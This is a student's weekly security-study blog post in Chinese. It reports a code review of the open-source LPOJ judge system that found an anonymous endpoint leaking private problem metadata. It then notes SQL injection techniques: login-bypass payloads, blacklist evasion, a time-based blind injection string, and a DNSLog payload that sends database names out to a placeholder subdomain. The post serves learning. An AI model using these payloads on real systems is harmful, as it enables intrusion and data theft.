@@ -1,0 +1,84 @@
+<!DOCTYPE html><html lang="zh" data-theme="system"><head><meta charset="UTF-8"><meta name="viewport" content="width=device-width, initial-scale=1"><meta name="generator" content="Astro v7.5.1"><meta name="description" content="写周报写周报"><meta name="theme-color" content="#faf9f6"><link rel="canonical" href="https://dbugdebug.github.io/zh/blog/weekly-report-01/"><link rel="alternate" type="application/rss+xml" title="DBUG RSS" href="/rss.xml"><link rel="icon" type="image/png" sizes="192x192" href="/favicon.png"><link rel="apple-touch-icon" href="/favicon.png"><script>
+      try {
+        const savedTheme = localStorage.getItem("theme");
+        document.documentElement.dataset.theme = savedTheme === "light" || savedTheme === "dark" ? savedTheme : "system";
+      } catch {
+        document.documentElement.dataset.theme = "system";
+      }
+    </script><title>web周报1 — DBUG</title><link rel="stylesheet" href="/_astro/BaseLayout.yYWdMEgM.css"></head><body><a class="skip-link" href="#main-content">跳到正文</a><div class="site-shell"><header class="site-header"><a class="wordmark" href="/zh/" aria-label="DBUG"><span>DBUG</span></a><nav class="main-nav" aria-label="Main navigation"><a href="/zh/blog/" aria-current="page">文章</a><a href="/zh/projects/">在做的事</a><a href="/zh/about/">关于</a><a href="/zh/search/" class="nav-search">⌕ <span>搜索</span></a><a href="/en/" class="lang-switch">EN</a><button class="theme-toggle" type="button" aria-label="切换深浅主题" title="切换深浅主题" aria-pressed="false">◐</button></nav></header><main id="main-content"><article class="article" data-pagefind-body><header class="article-header"><a class="back-link" href="/zh/blog/">← 返回文章</a><p class="eyebrow">文章 / WEB</p><h1>web周报1</h1><p class="article-description">写周报写周报</p><div class="post-meta"><time datetime="2026-12-12T00:00:00.000Z">2026年12月12日</time><span>· web / Blog</span></div></header><div class="prose"><h1 id="web周报1">web周报1</h1>
+<p>感觉比较困难（大虚）</p>
+<p>但是还是有一些比较有意思的事情，</p>
+<h2 id="lpoj-code-review">LPOJ code review</h2>
+<p>因为周四有程序设计新生赛，根据群里面大手子的点拨，决定对新生赛系统进行测试，即<code>https://github.com/Linzecong/LPOJ/</code>，原计划部署ARTEX自动渗透。不过时间比较紧张。当时已经是周三晚上，既然系统是开源的不如先进行code review。review 发现有匿名接口泄露私有题目元数据 <code>GET /api/problemdata/?auth=2 </code>该接口序列化全部 <code>ProblemData</code> 字段，因此会暴露题目 ID、标题、权限状态和标签等元数据。但是题目正文无法获取</p>
+<p>在LPOJ/Backend/problem/views.py中</p>
+<pre class="astro-code github-dark" style="background-color:#24292e;color:#e1e4e8; overflow-x: auto;" tabindex="0" data-language="python"><code><span class="line"><span style="color:#F97583">class</span><span style="color:#B392F0"> ProblemDataView</span><span style="color:#E1E4E8">(</span><span style="color:#B392F0">viewsets</span><span style="color:#E1E4E8">.</span><span style="color:#B392F0">ModelViewSet</span><span style="color:#E1E4E8">):</span></span></code></pre>
+<p>在LPOJ/Backend/problem/serializers.py中</p>
+<pre class="astro-code github-dark" style="background-color:#24292e;color:#e1e4e8; overflow-x: auto;" tabindex="0" data-language="python"><code><span class="line"><span style="color:#F97583">class</span><span style="color:#B392F0"> ProblemDataSerializer</span><span style="color:#E1E4E8">(</span><span style="color:#B392F0">serializers</span><span style="color:#E1E4E8">.</span><span style="color:#B392F0">ModelSerializer</span><span style="color:#E1E4E8">):</span></span>
+<span class="line"><span style="color:#F97583">    class</span><span style="color:#B392F0"> Meta</span><span style="color:#E1E4E8">:</span></span>
+<span class="line"><span style="color:#E1E4E8">        model </span><span style="color:#F97583">=</span><span style="color:#E1E4E8"> ProblemData</span></span>
+<span class="line"><span style="color:#E1E4E8">        fields </span><span style="color:#F97583">=</span><span style="color:#9ECBFF"> '__all__'</span></span></code></pre>
+<p>在permission.py中</p>
+<pre class="astro-code github-dark" style="background-color:#24292e;color:#e1e4e8; overflow-x: auto;" tabindex="0" data-language="python"><code><span class="line"><span style="color:#F97583">class</span><span style="color:#B392F0"> ManagerOnly</span><span style="color:#E1E4E8">(</span><span style="color:#B392F0">permissions</span><span style="color:#E1E4E8">.</span><span style="color:#B392F0">BasePermission</span><span style="color:#E1E4E8">):</span></span>
+<span class="line"><span style="color:#F97583">    def</span><span style="color:#B392F0"> has_permission</span><span style="color:#E1E4E8">(self, request, view):</span></span>
+<span class="line"><span style="color:#F97583">        if</span><span style="color:#E1E4E8"> getVisitorPermission(request) </span><span style="color:#F97583">==</span><span style="color:#79B8FF"> False</span><span style="color:#E1E4E8">:</span></span>
+<span class="line"><span style="color:#F97583">            return</span><span style="color:#79B8FF"> False</span></span>
+<span class="line"><span style="color:#F97583">        if</span><span style="color:#E1E4E8"> request.method </span><span style="color:#F97583">in</span><span style="color:#E1E4E8"> permissions.</span><span style="color:#79B8FF">SAFE_METHODS</span><span style="color:#E1E4E8">:</span></span>
+<span class="line"><span style="color:#F97583">            return</span><span style="color:#79B8FF"> True</span></span></code></pre>
+<p>也就是说参数 <code>?auth=2</code>直接爽吃。</p>
+<p>BTW，虽然和反序列化漏洞没关系，但是我还是了解了一下 ==程序把内存对象转成字节流/字符串（序列化），再在可控输入下还原成对象（反序列化），如果还原过程能触发危险方法或篡改对象状态，就能导致 RCE、任意文件读写或权限绕过==</p>
+<p>继续review，为了获取比赛题目正文<code>/api/contestproblem/?contestid=</code>和<code>GET /api/problem/{题目ID}/</code>接口里面发现对象权限检查允许普通用户读取 <code>auth=1</code> 和 <code>auth=3</code> 的题目，但是<code>auth=2</code>才是private比赛。就此作罢，打算后面在回来搞搞，mark了一处地点。</p>
+<h2 id="sql注入">SQL注入</h2>
+<p>因为在考核赛的苦手行为，我将严肃学习sql注入，当然不只使用sqlmap（嘻嘻。不过周报好像要严肃一点，严肃啊，严肃。</p>
+<h3 id="概念">概念</h3>
+<ul>
+<li>SQL 注入是一种将 SQL 代码插入或添加到应用（用户）的输入参数中，之后再将这些参数传递给后台的 SQL 服务器加以解析并执行的攻击。</li>
+<li>攻击者能够修改 SQL 语句，该进程将与执行命令的组件（如数据库服务器、应用服务器或 WEB 服务器）拥有相同的权限。</li>
+<li>如果 WEB 应用开发人员无法确保在将从 WEB 表单、cookie、输入参数等收到的值传递给 SQL 查询（该查询在数据库服务器上执行）之前已经对其进行过验证，通常就会出现 SQL 注入漏洞。</li>
+</ul>
+<p>太长不看：就是传入的参数直接接到sql语句里面去了，就可以搞点小动作了。</p>
+<h3 id="万能密码">万能密码</h3>
+<ul>
+<li><code>admin' --</code></li>
+<li><code>admin' #</code></li>
+<li><code>admin'/*</code></li>
+<li><code>' or 1=1--</code></li>
+<li><code>' or 1=1#</code></li>
+<li><code>' or 1=1/*</code></li>
+<li><code>') or '1'='1--</code></li>
+<li><code>') or ('1'='1--</code></li>
+<li>以不同的用户登陆 <code>' UNION SELECT 1, 'anotheruser', 'doesnt matter', 1--</code></li>
+</ul>
+<p>上面讲到了万能密码，要了解<code>–--</code>和<code>''</code></p>
+<h3 id="注释">注释</h3>
+<p>行间 – 和 # 行内 /* */ 用来截断后面的语句。强制爱，不，是强制执行我们的1 = 1之类的注入语句，防止干扰喵。</p>
+<p>对了，/*! … <em>/是mysql专属的，利用这一点，还可以创造探针，/</em>!32302 1/0, */ 表示<strong>仅当 MySQL 版本 ≥ 3.23.02 时</strong>才把里面的内容当 SQL 执行；版本更低则当普通注释忽略。用来判断目标是不是 MySQL 以及大致版本区间。</p>
+<h3 id="绕过">绕过…</h3>
+<p>依旧是web苦手，想办法绕过喵。有waf黑名单，admin，或者引号都被ban了。可以用<code>0x61646D696E</code>硬编码（hex）或者char函数<code>CHAR(97, 100, 109, 105, 110)</code>，</p>
+<pre class="astro-code github-dark" style="background-color:#24292e;color:#e1e4e8; overflow-x: auto;" tabindex="0" data-language="sql"><code><span class="line"><span style="color:#F97583">SELECT</span><span style="color:#9ECBFF"> 'a'</span><span style="color:#9ECBFF"> 'd'</span><span style="color:#9ECBFF"> 'mi'</span><span style="color:#9ECBFF"> 'n'</span><span style="color:#E1E4E8">;</span></span>
+<span class="line"><span style="color:#F97583">SELECT</span><span style="color:#79B8FF"> CONCAT</span><span style="color:#E1E4E8">(</span><span style="color:#9ECBFF">'a'</span><span style="color:#E1E4E8">, </span><span style="color:#9ECBFF">'d'</span><span style="color:#E1E4E8">, </span><span style="color:#9ECBFF">'m'</span><span style="color:#E1E4E8">, </span><span style="color:#9ECBFF">'i'</span><span style="color:#E1E4E8">, </span><span style="color:#9ECBFF">'n'</span><span style="color:#E1E4E8">);</span></span>
+<span class="line"><span style="color:#F97583">SELECT</span><span style="color:#E1E4E8"> CONCAT_WS(</span><span style="color:#9ECBFF">''</span><span style="color:#E1E4E8">, </span><span style="color:#9ECBFF">'a'</span><span style="color:#E1E4E8">, </span><span style="color:#9ECBFF">'d'</span><span style="color:#E1E4E8">, </span><span style="color:#9ECBFF">'m'</span><span style="color:#E1E4E8">, </span><span style="color:#9ECBFF">'i'</span><span style="color:#E1E4E8">, </span><span style="color:#9ECBFF">'n'</span><span style="color:#E1E4E8">);</span></span>
+<span class="line"><span style="color:#F97583">SELECT</span><span style="color:#E1E4E8"> GROUP_CONCAT(</span><span style="color:#9ECBFF">'a'</span><span style="color:#E1E4E8">, </span><span style="color:#9ECBFF">'d'</span><span style="color:#E1E4E8">, </span><span style="color:#9ECBFF">'m'</span><span style="color:#E1E4E8">, </span><span style="color:#9ECBFF">'i'</span><span style="color:#E1E4E8">, </span><span style="color:#9ECBFF">'n'</span><span style="color:#E1E4E8">);</span></span></code></pre>
+<p>来绕过绕过字符串黑名单，</p>
+<h3 id="没有回显盲注">没有回显——盲注</h3>
+<p>怎么办？</p>
+<p>盲注，比如有sql注入漏洞，但是不知道据库名，页面又不会把数据库报错或查询结果直接显示出来，想要搞出数据库名，有2种传统的方法，布尔盲注和时间盲注</p>
+<h4 id="布尔盲注">布尔盲注</h4>
+<p>页面虽然不显示具体数据，但当 SQL 条件为“真”和“假”时，页面返回的内容不同（例如：条件为真时正常显示文章，条件为假时页面空白或提示“文章不存在”）</p>
+<p>写二分的py脚本或者用sqlmap</p>
+<h4 id="时间盲注">时间盲注</h4>
+<p>当页面连“真/假”状态的差异都没有（无论输入什么，页面永远返回相同的“查询已提交”提示）时，只能通过故意让数据库“卡顿”几秒，根据网页加载时间来判断条件是否成立。利用 <code>SLEEP()</code> 函数（<code>id=1' AND IF(ASCII(SUBSTR(database(),1,1))=115, SLEEP(5), 0)--+</code>），如果网页转圈圈等待了 <strong>5 秒</strong> 或更久才加载完成，说明条件为真（首字母是 <code>s</code>）；如果瞬间加载完成，说明条件为假</p>
+<p>纯坐牢</p>
+<h3 id="不如直接改成有回显怎么样dnslog注入">不如直接改成有回显怎么样——DNSLog注入</h3>
+<p>如果目标服务器允许出网且权限满足，用 DNSLog 几秒钟就能拿到全部数据，省时省力</p>
+<ol>
+<li><strong>取专属子域名</strong>。通过在线平台（如 <code>dnslog.cn</code> 或 <code>ceye.io</code>）获取一个临时子域名（例如 <code>abcd.dnslog.cn</code>）。</li>
+<li><strong>构造恶意请求</strong>。在存在漏洞的地方，将敏感查询结果（如数据库名、命令执行结果）拼接在专属子域名的前面，形成多级域名（如 <code>root.abcd.dnslog.cn</code>）。</li>
+<li><strong>触发网络请求</strong>。诱导目标服务器发起网络请求或文件读取，触发系统的 DNS 解析。MySQL 中通常利用 <code>load_file()</code> 函数访问远程 UNC 路径（<code>\\域名\文件</code>）来触发 DNS 请求，比如<code>' AND IF((SELECT LOAD_FILE(CONCAT('\\\\', (SELECT database()), '.abcd.dnslog.cn\\abc'))), 1, 0)--+</code>在 Windows server上MySQL 的配置项 <code>secure_file_priv</code> 为空，允许读取任意项。</li>
+<li><strong>查看解析日志</strong>。回到 DNSLog 平台查看解析记录，提取子域名前缀中的明文数据。</li>
+</ol>
+<p>DNSLog也同样用于其他的漏洞，比如无回显命令执行（RCE）。执行系统命令后页面无任何变化，可通过 <code>ping</code> 或 <code>curl</code> 将命令结果带出，快速验证漏洞是否存在。无回显的 SSRF / XXE / XSS。用于探测内网连通性或确认漏洞是否成功触发</p>
+<p>同理，可以自己部署探针，类似OAST探针，例如 Burp Collaborator之类的。支持DNS、HTTP/HTTPS、SMTP（邮件）、LDAP/RMI（常用于 Java 反序列化）等。本质上就是靠服务器充当内鬼自己访问我们的陷阱，当然是要带着想要的数据来哦。</p>
+<h2 id="ref">Ref</h2>
+<p><a href="https://www.cnblogs.com/qiushuo/p/17485659.html">SQL盲注？这一篇就够了</a></p>
+<p><a href="https://www.cnblogs.com/CVE-Lemon/p/17806229.html">DNSlog注入(利用DNSlog平台将SQL盲注变成回注入)</a></p>
+</div></article></main><footer class="site-footer"><div><span>© 2026 DBUG</span></div><div class="footer-links"><a href="/rss.xml">RSS</a><a href="https://github.com/dbugdebug" target="_blank" rel="noreferrer">GitHub ↗</a><a href="/en/">English</a></div></footer></div><script type="module">var e=document.documentElement,t=document.querySelector(`.theme-toggle`),n=()=>e.dataset.theme===`dark`||e.dataset.theme===`system`&&window.matchMedia(`(prefers-color-scheme: dark)`).matches,r=t=>e.lang===`zh`?`切换为${t?`浅色`:`深色`}主题`:`Switch to ${t?`light`:`dark`} theme`;t?.setAttribute(`aria-pressed`,String(n())),t&&(t.setAttribute(`aria-label`,r(n())),t.setAttribute(`title`,r(n()))),t?.addEventListener(`click`,()=>{let i=n()?`light`:`dark`;e.dataset.theme=i,t.setAttribute(`aria-pressed`,String(i===`dark`)),t.setAttribute(`aria-label`,r(i===`dark`)),t.setAttribute(`title`,r(i===`dark`));try{localStorage.setItem(`theme`,i)}catch{}});</script></body></html>
